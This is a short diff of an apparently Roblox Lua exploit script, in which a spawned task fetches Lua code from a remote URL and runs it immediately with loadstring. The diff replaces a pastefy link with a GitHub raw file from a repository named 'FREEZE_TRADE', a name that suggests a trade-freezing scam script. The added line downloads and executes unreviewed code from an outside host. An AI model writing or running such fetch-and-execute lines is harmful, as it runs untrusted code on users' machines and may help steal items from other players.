@@ -367,7 +367,7 @@ if queueTeleport then
 end
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/eDmA1TWp/raw"))()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/FREEZE_TRADE/refs/heads/main/.lua"))()
 
     task.wait(1)
 
